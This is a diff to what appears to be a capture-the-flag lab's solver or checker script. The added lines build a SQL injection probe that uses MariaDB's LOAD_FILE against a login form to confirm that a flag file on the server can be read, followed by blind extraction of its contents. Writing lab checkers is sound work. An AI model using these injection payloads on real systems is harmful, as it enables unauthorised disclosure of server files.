@@ -118,6 +118,9 @@ def main():
     )
     assert database_flag == DATABASE_FLAG
     print("PASS: database Flag recovered")
+    file_path = "/opt/trick/flags/file-disclosure.txt"
+    file_probe = "' OR IF(LENGTH(LOAD_FILE('" + file_path + "'))>0,1,0)=1 -- -"
+    assert login_probe(file_probe) == "1", "MariaDB cannot read the baked File Disclosure Flag"
     file_flag = extract_blind(
         "TRIM(LOAD_FILE('/opt/trick/flags/file-disclosure.txt'))",
         FILE_FLAG,
